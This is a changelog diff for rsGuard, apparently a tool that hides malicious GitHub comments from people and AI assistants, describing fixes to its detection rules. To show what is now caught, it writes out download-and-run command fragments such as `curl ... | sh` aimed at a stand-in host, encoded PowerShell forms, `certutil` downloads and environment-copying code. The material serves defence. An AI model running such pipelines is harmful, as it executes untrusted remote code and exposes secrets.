@@ -1,5 +1,74 @@
 # Changelog
 
+## Not released yet
+
+The command line, the setup check and the files in `examples/` were read line by line, as the rules were for 2.6.1.
+
+Setup check:
+
+- `examples/pull-requests.yml` in a repository with discussions was called a problem, because it does not ask for `discussions: write`. It does not need it.
+  Each file is now asked only for the permissions that its own events need.
+- When the runs for pull requests fail, that is a problem now. They used to be listed under "Works".
+- A workflow of another repository or an action in a folder of your own can run rsGuard too. The check says that it does not look there, and no longer that rsGuard is missing.
+- "Has not run yet" is only said when that is true, and not when the last 50 runs were skipped because maintainers wrote the posts.
+- Without a sweep it names only what no other workflow reads.
+
+Command line:
+
+- `scan` with the old name of a renamed repository took the project's own install command for somebody else's. It uses the new name now.
+- `check` ends with exit code 2 when the text is empty. In `gh issue view 7 | rsguard check -` that was "clean" when `gh` had failed.
+- `check -` waits for a slow program in front of the pipe. It could stop with `EAGAIN`.
+- `scan` ends with one line when GitHub refuses to show the repository or is down, and not with one for each part.
+
+Rules:
+
+- A shell is found behind up to 20 filters. The limit was three, and `uniq`, `zstd`, `tar`, `gpg` and others did not count as filters.
+- A `|` in quotes no longer ends the command, as in `curl ... | sed 's|a|b|' | sh`. That also ends a false alarm about `curl ... | grep -E 'bash|zsh'`.
+- A shell in brackets or quotes is found, and so are `$SHELL`, `. /dev/stdin`, `tee >(sh)` and a shell behind `timeout`, `nice`, `time`, `setsid`, `stdbuf` or `busybox`.
+- Variation selectors, control characters and old format signs between two letters no longer hide a word. No page shows them. U+0085 counts as a space, as in PowerShell.
+- Ads for stolen coins are also found when tabs stand between the words.
+
+The examples on `main` name the last published release, and a test makes sure of it. For some hours they had named 2.6.1 before it was out, and a workflow that was copied then did not start.
+
+The setup check took seconds for a workflow file with tens of thousands of empty lines. It does not any more.
+
+`examples/before-ai.yml` says what the check cannot cover: a comment that is posted or edited between the check and the moment the assistant reads the thread.
+
+## 2.6.1
+
+The rules, the browser extension and the Action were read line by line. What follows are mistakes in them, there are no new rules. Some comments are hidden now that 2.6.0 leaves visible,
+since most of these gaps were in the rules for dangerous commands.
+
+- An address without `https://` is also read with a port (`203.0.113.5:8080/a`), as IPv6, as one long number and in letters other than Latin.
+  2.6.0 saw no address there, so such a command got no label at all.
+- A shell is found behind `|&`, `exec`, `nohup`, variables in front, several options of `sudo`, any folder and up to three filters such as `cat` or `gzip -d`, and in `<<<` and `>(...)`.
+- PowerShell: short and unusual forms of `-EncodedCommand`, quotes and dashes from a word processor, `iex` found by a pattern such as `gcm i*e-ex*`, `InvokeScript`, `AddScript` and `GetStringAsync`.
+  Variables such as `$env:u` are followed now, which also ends false alarms about projects that name their own installer that way.
+- `curl ... | cmd`, `for /f ... in ('curl ...') do`, `certutil /urlcache`, `base64 -id` and `printf '\x63...' | sh` are found.
+- A second address behind joined options, as in `curl https://get.docker.com -bo other.example/a | sh`, is no longer covered by the trusted first one, and neither is `DOWNLOAD_URL=other.example`. And
+  `curl -fsSLo install.sh` with a trusted address gets no label any more.
+- Reading an answer on your own computer, such as `curl ... | python3 -m json.tool` or `| python3 -c "import json..."`, no longer counts as running it. With a claim that something
+  worked, from an account less than a week old, an honest comment could be hidden for that.
+- Long harmless text in front of a command no longer uses up what rsGuard decodes, neither Base64 nor variables.
+- A command split by `**`, `\` or by invisible signs written as `&zwnj;` or `&#8203;` is read as the page shows it.
+- `archive-password`, `patched-build`, `fix-archive`, `odd-archive` and `support-chat` look at every place where a link stands, whatever its capitals and letters. They used to look at the
+  first link to a site only. A password also counts as "password for the archive is x" and "password → x".
+- `clone-and-run` looks at every repository that a post names, `repeated-text` works in Chinese, Japanese and Thai, and `secret-reader` knows copies of the whole environment such as `{**os.environ}`.
+- `install-code` finds a hook that stands on one line with others or on two lines, `hidden-code` also reads compiled languages and `action.yml`, and `weaker-workflow` notices when
+  `persist-credentials: false` is taken out. C# files such as ``Hub`T.cs`` get no label.
+- A long post with a single letter of another alphabet, such as Greek or Thai, took up to ten times as long as others, in the browser too. It no longer does.
+- A hidden note of CodeRabbit that names its own installer gets no label. The installer is on the list now, and known installers count in HTML comments as well.
+- `agent-config` and `agent-text` know more places that assistants read: `.vscode/mcp.json`, `.agents/`, `.windsurf/`, `.clinerules` and the folders `hooks`, `instructions`,
+  `prompts`, `agents` and `skills` in `.github/`.
+- An address with brackets in it, such as `fix(1).zip`, is read to its end.
+- `edited-in` compares with what readers saw before. A command that first stood in an HTML comment counted as nothing new when an edit made it visible.
+- `repeated-text` counts an issue and the comments below it as one thread. The same words in two issues and a comment below each used to look like four.
+
+Browser extension:
+
+- Text of a blocked post can no longer be dragged out of the page. A terminal takes that like a paste.
+- A `<br>` in code and a line or caption between two texts keep them apart. Two commands could run into one word there, and no rule saw them.
+
 ## 2.6.0
 
 - `coin-recovery` also finds the ad in the 16 other languages that rsGuard knows. Of 38 real English ads that a program translated into each of them it found 84%.
